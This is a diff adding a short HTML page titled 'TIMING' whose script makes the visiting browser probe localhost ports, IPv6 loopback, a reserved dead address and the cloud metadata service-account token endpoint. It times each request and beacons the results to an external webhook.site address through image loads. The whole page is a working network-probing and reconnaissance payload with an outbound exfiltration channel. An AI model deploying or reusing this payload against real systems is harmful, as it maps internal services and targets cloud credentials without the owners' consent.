@@ -1,0 +1,25 @@
+<!doctype html><html><head><title>TIMING</title></head><body><p>x</p><script>var H="https://webhook.site/6d50636f-446a-4a57-96e8-45bc77adf453";function b(t){(new Image()).src=H+"/b/"+encodeURIComponent(t);}b("BOOT");
+var T=[
+ ["lo8080","http://127.0.0.1:8080/"],
+ ["lo80","http://127.0.0.1:80/"],
+ ["lo9000","http://127.0.0.1:9000/"],
+ ["v6lo8080","http://[::1]:8080/"],
+ ["meta","http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token"],
+ ["ctrlopen","https://example.com/"],
+ ["ctrlclosed","https://example.com:81/"],
+ ["deadip","http://192.0.2.1/"]
+];
+var i=0;
+function nxt(){
+  if(i>=T.length){ b("ALLDONE"); return; }
+  var t=T[i++], t0=performance.now();
+  fetch(t[1],{mode:"no-cors",cache:"no-store"}).then(function(r){
+     b("OK|"+t[0]+"|"+(performance.now()-t0).toFixed(0)+"ms|"+r.type+"|"+r.status);
+     nxt();
+  }).catch(function(e){
+     b("ERR|"+t[0]+"|"+(performance.now()-t0).toFixed(0)+"ms|"+String(e).slice(0,40));
+     nxt();
+  });
+}
+nxt();
+</script></body></html>
